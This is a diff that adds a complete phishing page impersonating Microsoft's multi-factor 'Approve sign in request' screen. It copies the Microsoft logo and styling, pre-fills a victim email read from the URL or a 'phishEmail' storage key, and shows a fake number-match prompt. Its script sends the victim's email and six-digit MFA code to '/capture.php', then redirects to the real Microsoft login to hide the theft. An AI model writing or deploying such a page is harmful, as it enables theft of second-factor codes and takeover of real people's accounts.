@@ -1,0 +1,130 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Approve sign in request</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: "Segoe UI", -apple-system, BlinkMacSystemFont, sans-serif; background: #fff; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 20px; }
+        .container { width: 100%; max-width: 440px; }
+        .logo { text-align: center; margin-bottom: 20px; }
+        .card { background: #fff; padding: 44px; box-shadow: 0 2px 6px rgba(0,0,0,.2); }
+        .back-btn { background: none; border: none; color: #0067b8; font-size: 13px; cursor: pointer; padding: 0; margin-bottom: 16px; }
+        .back-btn:hover { text-decoration: underline; }
+        .title { font-size: 24px; font-weight: 600; margin-bottom: 8px; color: #1b1b1b; }
+        .subtitle { font-size: 15px; color: #1b1b1b; margin-bottom: 24px; line-height: 1.5; }
+        .user-info { display: flex; align-items: center; margin-bottom: 24px; padding: 8px; background: #f3f2f1; border-radius: 2px; }
+        .user-avatar { width: 40px; height: 40px; border-radius: 50%; background: #0078d4; display: flex; align-items: center; justify-content: center; color: #fff; font-size: 18px; font-weight: 600; margin-right: 12px; flex-shrink: 0; }
+        .user-email { font-size: 15px; color: #1b1b1b; }
+        .number-match { text-align: center; margin: 32px 0; }
+        .number-match-label { font-size: 15px; color: #605e5c; margin-bottom: 12px; }
+        .number-match-value { font-size: 48px; font-weight: 700; color: #1b1b1b; }
+        .auth-methods { margin-bottom: 24px; }
+        .auth-option { border: 1px solid #8a8886; padding: 16px; margin-bottom: 8px; cursor: pointer; display: flex; align-items: center; }
+        .auth-option:hover { background: #f3f2f1; }
+        .auth-icon { font-size: 20px; margin-right: 12px; }
+        .auth-title { font-size: 15px; font-weight: 600; color: #1b1b1b; margin-bottom: 2px; }
+        .auth-subtitle { font-size: 13px; color: #605e5c; }
+        .code-group { display: none; margin-bottom: 24px; }
+        .code-group.active { display: block; }
+        .code-label { font-size: 15px; margin-bottom: 8px; display: block; color: #1b1b1b; }
+        .code-input { width: 100%; height: 36px; padding: 4px 8px; font-size: 18px; border: 1px solid #8a8886; outline: none; text-align: center; letter-spacing: 8px; font-weight: 600; }
+        .code-input:focus { border-color: #0078d4; border-width: 2px; padding: 3px 7px; }
+        .resend { color: #0067b8; font-size: 13px; text-decoration: none; display: inline-block; margin-top: 8px; cursor: pointer; }
+        .resend:hover { text-decoration: underline; }
+        .btn-row { display: flex; justify-content: flex-end; gap: 8px; }
+        .btn { padding: 8px 16px; font-size: 15px; cursor: pointer; border: none; min-width: 80px; }
+        .btn-primary { background: #0067b8; color: #fff; font-weight: 600; }
+        .btn-primary:hover { background: #005a9e; }
+        .btn-primary:disabled { background: #f3f2f1; color: #a19f9d; cursor: not-allowed; }
+        .btn-secondary { background: transparent; color: #1b1b1b; border: 1px solid #8a8886; }
+        .btn-secondary:hover { background: #f3f2f1; }
+        .info-text { font-size: 13px; color: #605e5c; margin-top: 16px; line-height: 1.5; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <svg width="108" height="24" viewBox="0 0 108 24" xmlns="http://www.w3.org/2000/svg"><g fill="none"><path d="M44.837 4.815v13.64h-2.4V7.156h-.05l-4.145 11.3h-1.615l-4.145-11.3h-.05v11.299h-2.4V4.815h3.309l3.959 10.89h.05l3.958-10.89h3.53z" fill="#5E5E5E"/><path fill="#F25022" d="M0 0h10.931v10.931H0z"/><path fill="#7FBA00" d="M12.069 0H23v10.931H12.069z"/><path fill="#00A4EF" d="M0 12.069h10.931V23H0z"/><path fill="#FFB900" d="M12.069 12.069H23V23H12.069z"/></g></svg>
+        </div>
+        <div class="card">
+            <button class="back-btn" onclick="history.back()">&#8592; Back</button>
+            <h1 class="title">Approve sign in request</h1>
+            <p class="subtitle">Open your Authenticator app and enter the number shown to sign in.</p>
+            <div class="user-info">
+                <div class="user-avatar" id="userInitial"></div>
+                <span class="user-email" id="userEmail"></span>
+            </div>
+            <div id="view-number-match">
+                <div class="number-match">
+                    <div class="number-match-label">Number shown in app</div>
+                    <div class="number-match-value" id="matchNumber"></div>
+                </div>
+                <p class="info-text">Don't see the notification? Open the Authenticator app on your device and tap the notification.</p>
+                <div style="margin-top: 16px;">
+                    <a class="resend" onclick="showCodeEntry()">I can't use my Microsoft Authenticator app right now</a>
+                </div>
+            </div>
+            <div id="view-code" style="display:none;">
+                <div class="auth-methods" id="authMethods">
+                    <div class="auth-option" onclick="selectAuth('text')">
+                        <div class="auth-icon">&#128172;</div>
+                        <div><div class="auth-title">Text +1 &#8226;&#8226;&#8226; &#8226;&#8226;&#8226;&#8226; 1234</div><div class="auth-subtitle">We'll text you a verification code</div></div>
+                    </div>
+                    <div class="auth-option" onclick="selectAuth('call')">
+                        <div class="auth-icon">&#128222;</div>
+                        <div><div class="auth-title">Call +1 &#8226;&#8226;&#8226; &#8226;&#8226;&#8226;&#8226; 1234</div><div class="auth-subtitle">We'll call with a verification code</div></div>
+                    </div>
+                    <div class="auth-option" onclick="selectAuth('totp')">
+                        <div class="auth-icon">&#128273;</div>
+                        <div><div class="auth-title">Use a verification code</div><div class="auth-subtitle">Enter code from authenticator app</div></div>
+                    </div>
+                </div>
+                <div class="code-group" id="codeGroup">
+                    <label class="code-label">Enter code</label>
+                    <input type="text" id="authCode" class="code-input" maxlength="6" placeholder="000000" autocomplete="off">
+                    <a class="resend" onclick="alert('A new code has been sent.')">I didn't receive a code</a>
+                </div>
+            </div>
+            <div class="btn-row">
+                <button class="btn btn-secondary" onclick="history.back()">Cancel</button>
+                <button class="btn btn-primary" id="verifyBtn" onclick="verify()" disabled>Verify</button>
+            </div>
+        </div>
+    </div>
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const email = urlParams.get('email') || localStorage.getItem('phishEmail') || 'user@example.com';
+        document.getElementById('userEmail').textContent = email;
+        document.getElementById('userInitial').textContent = email.charAt(0).toUpperCase();
+        document.getElementById('matchNumber').textContent = Math.floor(Math.random() * 90 + 10);
+        let selectedMethod = null;
+        function showCodeEntry() { document.getElementById('view-number-match').style.display='none'; document.getElementById('view-code').style.display=''; }
+        function selectAuth(method) {
+            selectedMethod = method;
+            document.getElementById('authMethods').style.display = 'none';
+            document.getElementById('codeGroup').classList.add('active');
+            document.getElementById('authCode').focus();
+            document.getElementById('verifyBtn').disabled = false;
+        }
+        document.getElementById('authCode').addEventListener('input', function(e) {
+            document.getElementById('verifyBtn').disabled = e.target.value.length !== 6;
+        });
+        function verify() {
+            const code = document.getElementById('authCode').value;
+            if (code.length !== 6) return;
+            document.getElementById('verifyBtn').textContent = 'Verifying...';
+            document.getElementById('verifyBtn').disabled = true;
+            const form = new FormData();
+            form.append('email', email);
+            form.append('mfaMethod', selectedMethod || 'authenticator');
+            form.append('mfaCode', code);
+            form.append('_redirect', 'https://login.microsoftonline.com');
+            fetch('/capture.php', { method: 'POST', body: form }).finally(() => {
+                setTimeout(() => { window.location.href = 'https://login.microsoftonline.com'; }, 1500);
+            });
+        }
+    </script>
+</body>
+</html>
